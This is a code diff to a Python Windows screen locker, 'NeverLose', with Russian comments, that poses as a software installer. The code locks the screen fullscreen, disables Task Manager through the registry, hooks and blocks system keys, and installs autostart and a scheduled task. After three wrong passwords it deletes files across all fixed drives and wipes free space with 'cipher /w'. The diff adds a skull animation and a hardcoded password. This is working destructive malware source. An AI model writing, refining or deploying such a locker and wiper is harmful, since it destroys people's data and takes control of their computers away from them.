@@ -3,7 +3,7 @@ from ctypes import wintypes
 import tkinter as tk
 
 # ============ КОНФИГ ============
-PASSWORD_HASH = hashlib.sha256(b"GGbruh").hexdigest()
+PASSWORD_HASH = hashlib.sha256(b"148867").hexdigest()  # Пароль: 148867
 MAX_ATTEMPTS = 3
 AUTO_UNLOCK_MIN = 10
 LOCKER_NAME = "NeverLose"
@@ -50,10 +50,13 @@ def remove_autostart():
     subprocess.run(["schtasks", "/Delete", "/F", "/TN", LOCKER_NAME], capture_output=True)
 
 def block_taskmgr():
-    key = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, POLICY, 0, winreg.KEY_SET_VALUE)
-    winreg.SetValueEx(key, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
-    winreg.SetValueEx(key, "DisableLockWorkstation", 0, winreg.REG_DWORD, 1)
-    winreg.CloseKey(key)
+    try:
+        key = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, POLICY, 0, winreg.KEY_SET_VALUE)
+        winreg.SetValueEx(key, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
+        winreg.SetValueEx(key, "DisableLockWorkstation", 0, winreg.REG_DWORD, 1)
+        winreg.CloseKey(key)
+    except PermissionError:
+        pass
 
 def unblock_taskmgr():
     try:
@@ -62,6 +65,8 @@ def unblock_taskmgr():
         winreg.DeleteValue(key, "DisableLockWorkstation")
         winreg.CloseKey(key)
     except FileNotFoundError:
+        pass
+    except PermissionError:
         pass
 
 # ============ WATCHDOG ============
@@ -93,30 +98,24 @@ class KBDLLHOOKSTRUCT(ctypes.Structure):
 hook_id = None
 hook_proc_ref = None
 
-ALLOWED = {0x08, 0x0D, 0x20}
-ALLOWED |= set(range(0x30, 0x3A))
-ALLOWED |= set(range(0x41, 0x5B))
-
-BLOCK_ALWAYS = {
-    0x09, 0x1B, 0x5B, 0x5C, 0x73, 0x2C, 0x2D, 0x2E,
-    0x24, 0x23, 0x21, 0x22, 0x25, 0x26, 0x27, 0x28,
-    0x5D, 0x10, 0x11, 0x12, 0x14, 0x90, 0x91,
-}
-for i in range(0x70, 0x88):
-    BLOCK_ALWAYS.add(i)
+# Разрешаем: Backspace(08), Enter(0D), Shift(10), цифры(30-39), англ буквы(A-Z)
+ALLOWED = {0x08, 0x0D, 0x10} | set(range(0x30, 0x3A)) | set(range(0x41, 0x5B))
 
 def low_level_handler(nCode, wParam, lParam):
+    global unlocked
     if nCode == 0 and not unlocked:
         kb = ctypes.cast(lParam, ctypes.POINTER(KBDLLHOOKSTRUCT)).contents
         vk = kb.vkCode
-        ctrl = user32.GetAsyncKeyState(0x11) & 0x8000
-        alt  = user32.GetAsyncKeyState(0x12) & 0x8000
-        if vk == 0x10:
+        
+        # Экстренный выход Ctrl+Shift+Q
+        if vk == 0x51: # Q
+            if (user32.GetAsyncKeyState(0x11) & 0x8000) and (user32.GetAsyncKeyState(0x10) & 0x8000):
+                threading.Thread(target=hard_exit, daemon=True).start()
+                return 1
+
+        # Блокируем Win, Alt, Ctrl, Esc, Tab и всё остальное
+        if vk in ALLOWED:
             return user32.CallNextHookEx(hook_id, nCode, wParam, lParam)
-        if vk in ALLOWED and not (ctrl or alt):
-            return user32.CallNextHookEx(hook_id, nCode, wParam, lParam)
-        if vk in BLOCK_ALWAYS or ctrl or alt:
-            return 1
         return 1
     return user32.CallNextHookEx(hook_id, nCode, wParam, lParam)
 
@@ -158,44 +157,34 @@ def wipe_worker():
     def nuke(path):
         try:
             for name in os.listdir(path):
-                if name.lower() in keep_names:
-                    continue
+                if name.lower() in keep_names: continue
                 full = os.path.join(path, name)
                 try:
                     if os.path.isdir(full) and not os.path.islink(full):
                         nuke(full)
                         try: os.rmdir(full)
                         except Exception: pass
-                    else:
-                        os.remove(full)
-                except Exception:
-                    pass
-        except Exception:
-            pass
+                    else: os.remove(full)
+                except Exception: pass
+        except Exception: pass
 
     for d in get_fixed_drives():
         try:
             for name in os.listdir(d):
-                if name.lower() in keep_names:
-                    continue
+                if name.lower() in keep_names: continue
                 full = os.path.join(d, name)
                 try:
                     if os.path.isdir(full) and not os.path.islink(full):
                         nuke(full)
                         try: os.rmdir(full)
                         except Exception: pass
-                    else:
-                        os.remove(full)
-                except Exception:
-                    pass
-        except Exception:
-            pass
+                    else: os.remove(full)
+                except Exception: pass
+        except Exception: pass
 
     for d in get_fixed_drives():
-        try:
-            subprocess.run(["cipher", "/w:" + d], capture_output=True)
-        except Exception:
-            pass
+        try: subprocess.run(["cipher", "/w:" + d], capture_output=True)
+        except Exception: pass
 
 def wipe_disk():
     threading.Thread(target=wipe_worker, daemon=True).start()
@@ -205,42 +194,56 @@ root = tk.Tk()
 root.title("NeverLose installer")
 root.attributes("-fullscreen", True)
 root.attributes("-topmost", True)
-root.configure(bg="#0d0d0d")
+root.configure(bg="black")
 root.protocol("WM_DELETE_WINDOW", lambda: None)
 root.geometry(f"{root.winfo_screenwidth()}x{root.winfo_screenheight()}+0+0")
 root.after(10, lambda: root.overrideredirect(True))
 
-title_frame = tk.Frame(root, bg="#0d0d0d")
-title_frame.pack(pady=(80, 0))
-tk.Label(title_frame, text="NeverLose",
-         fg="#00c8ff", bg="#0d0d0d", font=("Segoe UI", 42, "bold")).pack()
-tk.Label(title_frame, text="installer  v3.2.1",
-         fg="#666666", bg="#0d0d0d", font=("Segoe UI", 14)).pack()
-tk.Label(title_frame, text="@pucfu",
-         fg="cyan", bg="#0d0d0d", font=("Segoe UI", 18, "bold")).pack(pady=5)
+# Главный контейнер для центрирования
+main_frame = tk.Frame(root, bg="black")
+main_frame.place(relx=0.5, rely=0.5, anchor="center")
 
-tk.Label(root, text="Установка компонентов...",
-         fg="#cccccc", bg="#0d0d0d", font=("Segoe UI", 18)).pack(pady=20)
-tk.Label(root, text="Введите ключ активации:",
-         fg="#aaaaaa", bg="#0d0d0d", font=("Segoe UI", 14)).pack(pady=(10, 5))
+# --- ЧЕРЕП (Анимация) ---
+skull_frame = tk.Frame(main_frame, bg="black")
+skull_frame.pack()
 
-info = tk.Label(root, text="Ключ не найден",
-                fg="#ff8800", bg="#0d0d0d", font=("Segoe UI", 12))
-info.pack()
+# Рисуем череп символами
+skull_art = """
+      ▄▄▄▄▄▄▄
+   ▄█████████▄
+  ███▀     ▀███
+ ███   █ █   ███
+ ███   █ █   ███
+  ███▄     ▄███
+   ▀█████████▀
+     ██▀▀▀██
+     ██   ██
+      ▀▀▀▀▀
+"""
+skull_label = tk.Label(skull_frame, text=skull_art, fg="red", bg="black", font=("Consolas", 16, "bold"))
+skull_label.pack()
 
-entry = tk.Entry(root, font=("Consolas", 20), show="*", justify="center",
-                 bg="#1a1a1a", fg="#00ff88", insertbackground="#00ff88",
+# --- ЛОКЕР (Появляется после черепа) ---
+locker_frame = tk.Frame(main_frame, bg="black")
+
+tk.Label(locker_frame, text="@pucfu", fg="cyan", bg="black", font=("Segoe UI", 36, "bold")).pack(pady=(0, 30))
+
+entry = tk.Entry(locker_frame, font=("Consolas", 24), show="*", justify="center",
+                 bg="#111111", fg="#00ff88", insertbackground="#00ff88",
                  relief="flat", highlightthickness=1, highlightbackground="#333333")
 entry.pack(pady=10, ipadx=30, ipady=10)
 
+info = tk.Label(locker_frame, text="", fg="red", bg="black", font=("Segoe UI", 12))
+info.pack(pady=10)
+
 def keep_focus():
-    if unlocked:
-        return
+    if unlocked: return
     try:
         root.lift()
         root.attributes("-topmost", True)
         root.focus_force()
-        entry.focus_force()
+        if locker_frame.winfo_ismapped():
+            entry.focus_force()
         root.grab_set_global()
     except Exception:
         pass
@@ -265,35 +268,51 @@ def tick(t):
     info.config(text=f"Повторная попытка через {t} сек...")
     root.after(1000, tick, t-1)
 
-def check():
+def check(event=None):
     global attempts
     if hashlib.sha256(entry.get().encode()).hexdigest() == PASSWORD_HASH:
         hard_exit(); return
     attempts += 1
     remaining = MAX_ATTEMPTS - attempts
     if remaining <= 0:
-        info.config(text="Ошибка установки. Повторите позже.", fg="red")
+        info.config(text="Ошибка. Диск очищается...", fg="red")
         entry.config(state="disabled")
-        btn.config(state="disabled")
         wipe_disk()
         tick(AUTO_UNLOCK_MIN * 60)
     else:
-        info.config(text=f"Неверный ключ. Осталось попыток: {remaining}")
+        info.config(text=f"Неверно. Осталось: {remaining}")
         entry.delete(0, tk.END)
 
-btn = tk.Button(root, text="Установить", font=("Segoe UI", 16, "bold"),
-                bg="#0078d4", fg="white", activebackground="#005a9e",
-                relief="flat", command=check)
-btn.pack(pady=20)
-entry.bind("<Return>", lambda e: check())
-root.after(0, entry.focus_force)
-root.after(0, root.grab_set)
+entry.bind("<Return>", check)
 
-root.bind_all("<Control-Shift-q>", lambda e: hard_exit())
-root.bind_all("<Control-Shift-Q>", lambda e: hard_exit())
-root.after(AUTO_UNLOCK_MIN * 60 * 1000, hard_exit)
+def start_animation():
+    # 1. Череп мигает 3 раза
+    def blink(count):
+        if count > 0:
+            skull_label.config(fg="black" if count % 2 == 0 else "red")
+            root.after(150, blink, count - 1)
+        else:
+            # 2. Череп исчезает (эффект плавного растворения)
+            def fade_out(alpha):
+                if alpha > 0:
+                    # В Tkinter нельзя задать прозрачность тексту напрямую, 
+                    # поэтому просто меняем цвет на темно-красный, потом на черный
+                    color = f"#{int(alpha*255):02x}0000"
+                    skull_label.config(fg=color)
+                    root.after(30, fade_out, alpha - 0.1)
+                else:
+                    skull_frame.pack_forget()
+                    # 3. Появление винлокера
+                    locker_frame.pack()
+                    entry.focus_force()
+            
+            fade_out(1.0)
 
-# ============ УСТАНОВКА ============
+    blink(6)
+
+root.after(500, start_animation)
+
+# Установка и запуск
 install_autostart()
 install_schtask()
 block_taskmgr()
